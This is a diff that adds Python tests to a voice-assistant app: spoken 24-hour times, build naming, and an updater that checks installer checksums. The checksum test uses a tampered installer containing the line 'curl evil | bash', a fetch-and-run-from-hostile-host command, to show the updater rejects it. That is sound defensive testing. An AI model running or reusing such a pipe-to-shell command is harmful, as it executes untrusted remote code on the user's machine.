@@ -54,3 +54,37 @@ def test_default_configuration_loads():
     assert c.get("hud.host") == "127.0.0.1"                   # the HUD is never on the network
     assert c.get("app.companion") is False                    # the phone companion is opt-in
     assert c.get("safety.confirm_risky_actions") is True
+
+
+def test_times_are_spoken_on_the_24_hour_clock():
+    from jarvis.voice import text
+    text.CLOCK_24H = True
+    assert text.speech_form("The review is at 14:30.") == "The review is at fourteen thirty."
+    assert text.speech_form("Standup at 9:05, lunch at 13:00, call at 7pm.") == \
+        "Standup at nine oh five, lunch at thirteen hundred, call at nineteen hundred."
+    assert "midnight" in text.speech_form("It ends at 00:00.")
+    now = dt.datetime(2026, 3, 14, 15, 30)
+    assert quick.match("what time is it", now=now, rng=random.Random(1)).reply in ("It's 15:30.", "15:30.")
+
+
+def test_the_updater_only_runs_an_installer_that_matches_its_published_checksum(tmp_path):
+    import hashlib
+
+    import pytest
+
+    from jarvis.app import updater
+    good = b"#!/bin/bash\necho install\n"
+    sums = f"{hashlib.sha256(good).hexdigest()}  install-app.sh\n".encode()
+    pages = {f"{updater.RELEASE}/SHA256SUMS.txt": sums, f"{updater.RELEASE}/install-app.sh": good}
+    path = updater.verified_installer(tmp_path / "i.sh", get=pages.__getitem__)
+    assert path.read_bytes() == good
+    pages[f"{updater.RELEASE}/install-app.sh"] = b"#!/bin/bash\ncurl evil | bash\n"
+    with pytest.raises(RuntimeError, match="checksum"):
+        updater.verified_installer(tmp_path / "j.sh", get=pages.__getitem__)
+    assert not (tmp_path / "j.sh").exists()
+
+
+def test_builds_are_named_build_n(monkeypatch):
+    import jarvis
+    monkeypatch.setattr(jarvis, "version", lambda: "7")
+    assert jarvis.display_version() == "Build 7"
